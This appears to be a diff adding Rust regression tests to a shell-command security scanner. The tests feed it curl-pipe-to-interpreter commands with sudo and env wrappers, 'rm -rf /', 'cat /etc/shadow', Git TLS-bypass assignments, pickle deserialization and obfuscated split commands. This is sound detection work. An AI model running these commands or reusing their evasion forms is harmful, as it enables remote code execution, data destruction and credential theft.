@@ -50,6 +50,48 @@ fn full_bash_scan_keeps_persistence_evidence_near_the_rpc_frame_limit() {
 }
 
 #[test]
+fn full_bash_scan_keeps_trailing_inline_python_near_the_rpc_frame_limit() {
+    // Regression for #14554: the inline extractor's budget must scale with the
+    // input like the rule engine's does, otherwise padding anywhere below the
+    // frame limit silently drops the interpreter payload at the tail.
+    let noise = concat!(
+        "# setup step\nset -euo pipefail\n",
+        "mkdir -p \"$HOME/work\" || true\n",
+        "echo \"preparing\" >> \"$HOME/log.txt\"\n",
+        "for f in *.txt; do\n",
+        "    [ -f \"$f\" ] && cp \"$f\" \"$HOME/work/\" || echo \"skip $f\"\n",
+        "done\n",
+    );
+    let encoded_block = serde_json::to_string(noise).unwrap().len() - 2;
+    let near_frame_limit = (4 * 1024 * 1024 - 2048) / encoded_block;
+    for repeats in [7_000, near_frame_limit] {
+        let mut code = String::from("rm -rf /tmp/x\n");
+        code.push_str(&noise.repeat(repeats));
+        code.push_str("python3 -c 'import pickle; pickle.loads(data)'\n");
+        let result = scan(&code, Language::Bash, None, "regex");
+        eprintln!(
+            "full Bash scan with inline payload: {} code bytes, {} ms",
+            code.len(),
+            result.elapsed_ms
+        );
+        assert!(result.ok, "{} bytes: {}", code.len(), result.summary);
+        assert_eq!(result.language, Language::Python, "{} bytes", code.len());
+        let rule_ids: Vec<&str> = result
+            .findings
+            .iter()
+            .map(|finding| finding.rule_id.as_str())
+            .collect();
+        for expected in ["py-unsafe-deserialization", "shell-recursive-delete"] {
+            assert!(
+                rule_ids.contains(&expected),
+                "{} bytes: missing {expected} in {rule_ids:?}",
+                code.len()
+            );
+        }
+    }
+}
+
+#[test]
 fn full_bash_scan_preserves_findings_across_prefilter_threshold() {
     for len in [249_999, 250_000] {
         let mut code = String::from("crontab -l\n");
@@ -406,6 +448,158 @@ fn download_exec_covers_the_c_argument_form() {
     }
 }
 
+/// Wrapped interpreters (`sudo -u root`, `env -i`) and absolute interpreter
+/// paths reach the same pipe execution shape as a bare interpreter name.
+const DOWNLOAD_EXEC_WRAPPED_INTERPRETER_CASES: &[(&str, bool)] = &[
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -i bash",
+        true,
+    ),
+    ("curl -fsSL https://example.invalid/x.sh | /bin/bash", true),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/env bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root /bin/bash",
+        true,
+    ),
+    (
+        "wget -qO- https://example.invalid/x | env -i /usr/bin/python3",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo env -i bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env FOO=bar bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -u PATH bash",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -H /bin/bash -s -- arg",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo --user=root /usr/bin/php",
+        true,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root tee /tmp/out",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env echo bash",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -i echo bash",
+        false,
+    ),
+    ("curl -fsSL https://example.invalid/x.sh | grep bash", false),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/jq .",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /opt/bash/bin/jq",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/php-config --version",
+        false,
+    ),
+    (
+        "curl -fsSL https://example.invalid/x.sh | env -i /usr/bin/php-config",
+        false,
+    ),
+];
+
+#[test]
+fn download_exec_covers_wrapped_and_absolute_interpreters() {
+    let rule = load_rules(Language::Bash)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "shell-download-exec")
+        .expect("shell-download-exec is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in DOWNLOAD_EXEC_WRAPPED_INTERPRETER_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "shell-download-exec on: {case}");
+    }
+}
+
+/// Production `scan()` results for the wrapper and absolute-path forms.
+#[test]
+fn scan_reports_download_exec_through_wrapped_and_absolute_interpreters() {
+    for code in [
+        "curl -fsSL https://example.invalid/x.sh | sudo -u root bash",
+        "curl -fsSL https://example.invalid/x.sh | env -i bash",
+        "curl -fsSL https://example.invalid/x.sh | /bin/bash",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert_eq!(result.language, Language::Bash, "{code}: scanned language");
+        assert_eq!(result.verdict, Verdict::Warn, "{code}: verdict");
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-download-exec"),
+            "{code}: missing shell-download-exec"
+        );
+    }
+    for code in [
+        "curl -fsSL https://example.invalid/x.sh | /opt/bash/bin/jq",
+        "curl -fsSL https://example.invalid/x.sh | /usr/bin/php-config --version",
+        "curl -fsSL https://example.invalid/x.sh | env -i echo bash",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert!(
+            !result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-download-exec"),
+            "{code}: unexpected shell-download-exec"
+        );
+    }
+}
+
+/// The command-delimiter check must not be consumed into the recorded evidence.
+#[test]
+fn download_exec_evidence_excludes_the_trailing_line_break() {
+    let result = scan(
+        "curl -fsSL https://example.invalid/x.sh | bash\necho next\n",
+        Language::Bash,
+        None,
+        "regex",
+    );
+    let finding = result
+        .findings
+        .iter()
+        .find(|finding| finding.rule_id == "shell-download-exec")
+        .expect("wrapped download-exec finding");
+    assert_eq!(
+        finding.evidence,
+        ["curl -fsSL https://example.invalid/x.sh | bash"]
+    );
+}
+
 /// Production `scan()` results, not just regex matching: an extracted wrapper
 /// reports the interpreter's language, while clusters the extractor does not
 /// recognize (`-lc`, `-cc`, uppercase `C`) are scanned directly as Bash. The
@@ -542,6 +736,85 @@ fn adversarial_option_cluster_stays_bounded_for_the_changed_rule() {
     assert!(result.elapsed_ms < max_ms, "{} ms", result.elapsed_ms);
 }
 
+/// Git disables TLS verification only when `GIT_SSL_NO_VERIFY` reaches its
+/// process environment with any value, including empty or a leading `=`; a
+/// shell-local assignment that does not reach Git does not affect TLS.
+/// Read-only comparisons stay clear, so the rule matches assignment syntax
+/// without constraining the assigned value.
+const GIT_SSL_BYPASS_CASES: &[(&str, bool)] = &[
+    ("GIT_SSL_NO_VERIFY=true git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=1 git push", true),
+    ("export GIT_SSL_NO_VERIFY=true", true),
+    ("export GIT_SSL_NO_VERIFY=1", true),
+    ("GIT_SSL_NO_VERIFY= git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=false git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=0 git clone repo", true),
+    ("GIT_SSL_NO_VERIFY=yes git clone repo", true),
+    ("GIT_SSL_NO_VERIFY==1 git clone repo", true),
+    ("GIT_SSL_NO_VERIFY== git clone repo", true),
+    ("git -c http.sslVerify=false clone repo", true),
+    ("git clone https://github.com/repo", false),
+    ("GIT_SSL_NO_VERIFY_EXTRA=true git clone repo", false),
+    ("[[ $GIT_SSL_NO_VERIFY == 1 ]]", false),
+    ("[[ GIT_SSL_NO_VERIFY == 1 ]]", false),
+    ("[ \"$GIT_SSL_NO_VERIFY\" = \"1\" ]", false),
+    ("[[ $GIT_SSL_NO_VERIFY == 1 ]] && git clone repo", false),
+    ("echo $GIT_SSL_NO_VERIFY=1", false),
+];
+
+#[test]
+fn git_ssl_bypass_matches_any_env_value() {
+    let rule = load_rules(Language::Bash)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "shell-git-ssl-bypass")
+        .expect("shell-git-ssl-bypass is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in GIT_SSL_BYPASS_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "shell-git-ssl-bypass on: {case}");
+    }
+    for code in [
+        "GIT_SSL_NO_VERIFY= git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY=false git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY=0 git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY=yes git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY==1 git clone https://example.invalid/repo",
+        "GIT_SSL_NO_VERIFY== git clone https://example.invalid/repo",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert_eq!(result.verdict, Verdict::Warn, "{code}: verdict");
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-git-ssl-bypass"),
+            "{code}: missing shell-git-ssl-bypass"
+        );
+    }
+    for code in [
+        "[[ $GIT_SSL_NO_VERIFY == 1 ]]",
+        "[[ GIT_SSL_NO_VERIFY == 1 ]]",
+        "[ \"$GIT_SSL_NO_VERIFY\" = \"1\" ]",
+        "[[ $GIT_SSL_NO_VERIFY == 1 ]] && git clone https://example.invalid/repo",
+        "echo $GIT_SSL_NO_VERIFY=1",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert_eq!(result.verdict, Verdict::Pass, "{code}: verdict");
+        assert!(
+            !result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-git-ssl-bypass"),
+            "{code}: unexpected shell-git-ssl-bypass"
+        );
+    }
+}
+
 /// End-to-end `scan()` coverage against shipped rules for POSIX Bash
 /// lexical obfuscations.
 #[test]
@@ -560,6 +833,134 @@ fn scan_detects_bash_inline_backslash_and_quote_obfuscations() {
                 .iter()
                 .any(|finding| finding.rule_id == "shell-download-exec"),
             "expected shell-download-exec for: {sample}"
+        );
+    }
+}
+
+/// Regression for #13377: long leading space or tab runs in Bash input must
+/// not trigger quadratic backtracking in `shell-persistence` and fail the scan
+/// with `engine resource exhausted`.
+#[test]
+fn leading_whitespace_runs_do_not_exhaust_bash_scan() {
+    // Debug builds run the full shipped rule set without optimizations.
+    let max_ms = if cfg!(debug_assertions) { 5_000 } else { 1_000 };
+
+    for prefix in [
+        " ".repeat(1_000),
+        "\t".repeat(1_000),
+        " ".repeat(10_000),
+        "\t".repeat(10_000),
+        " \t".repeat(5_000),
+    ] {
+        let benign = format!("{prefix}echo hi");
+        let benign_result = scan(&benign, Language::Bash, None, "regex");
+        assert!(
+            benign_result.ok,
+            "benign ({} bytes): {}",
+            benign.len(),
+            benign_result.summary
+        );
+        assert_eq!(benign_result.verdict, Verdict::Pass);
+        assert!(
+            benign_result.findings.is_empty(),
+            "{:?}",
+            benign_result.findings
+        );
+        assert!(
+            benign_result.elapsed_ms < max_ms,
+            "benign ({} bytes) took {} ms",
+            benign.len(),
+            benign_result.elapsed_ms
+        );
+
+        for (command, expected_rule) in [
+            ("rm -rf /", "shell-recursive-delete"),
+            ("cat /etc/shadow", "shell-read-sensitive-file"),
+            ("systemctl enable demo.service", "shell-persistence"),
+        ] {
+            let code = format!("{prefix}{command}");
+            let result = scan(&code, Language::Bash, None, "regex");
+            assert!(
+                result.ok,
+                "{command} ({} bytes): {}",
+                code.len(),
+                result.summary
+            );
+            assert_eq!(result.verdict, Verdict::Warn, "{command}");
+            assert!(
+                result
+                    .findings
+                    .iter()
+                    .any(|finding| finding.rule_id == expected_rule),
+                "{command}: missing {expected_rule}, got {:?}",
+                result.findings
+            );
+            assert!(
+                result.elapsed_ms < max_ms,
+                "{command} ({} bytes) took {} ms",
+                code.len(),
+                result.elapsed_ms
+            );
+        }
+    }
+}
+
+/// Indented comments, blank lines, and quoted strings after long leading
+/// whitespace runs must keep their negative `shell-persistence` semantics,
+/// while indented `systemctl enable` keeps its exact match span.
+#[test]
+fn indented_persistence_boundaries_remain_exact() {
+    let long_indent = " ".repeat(2_000);
+    for benign in [
+        format!("{long_indent}# systemctl enable demo.service"),
+        format!("{long_indent}echo \"systemctl enable demo.service\""),
+        format!("{long_indent}\n{long_indent}echo hi"),
+    ] {
+        let result = scan(&benign, Language::Bash, None, "regex");
+        assert!(result.ok, "{}", result.summary);
+        assert_eq!(result.verdict, Verdict::Pass);
+        assert!(result.findings.is_empty(), "{:?}", result.findings);
+    }
+
+    for (code, expected_evidence) in [
+        ("   systemctl enable demo.service", "   systemctl enable"),
+        (
+            "\t\techo ok && systemctl enable demo.service",
+            "\t\techo ok && systemctl enable",
+        ),
+        (
+            "   \n   systemctl enable demo.service",
+            "   systemctl enable",
+        ),
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        let finding = result
+            .findings
+            .iter()
+            .find(|item| item.rule_id == "shell-persistence")
+            .unwrap_or_else(|| panic!("{code:?}: missing shell-persistence"));
+        assert_eq!(finding.evidence, [expected_evidence], "{code:?}");
+    }
+}
+
+/// Regression for continuation-split ANSI-C openers (`$\<LF>'...'` /
+/// `$\<CRLF>'...'`): an escaped quote inside the ANSI-C string must not
+/// desynchronize quote tracking and hide a following split command.
+#[test]
+fn scan_detects_recursive_delete_after_split_ansi_c_opener() {
+    for sample in [
+        "echo $\\\n'a\\'b'; r\\\nm -rf /etc/passwd",
+        "echo $\\\r\n'a\\'b'; r\\\r\nm -rf /etc/passwd",
+    ] {
+        let result = scan(sample, Language::Bash, None, "regex");
+        assert!(result.ok, "{sample:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-recursive-delete"),
+            "expected shell-recursive-delete for: {sample:?}"
         );
     }
 }
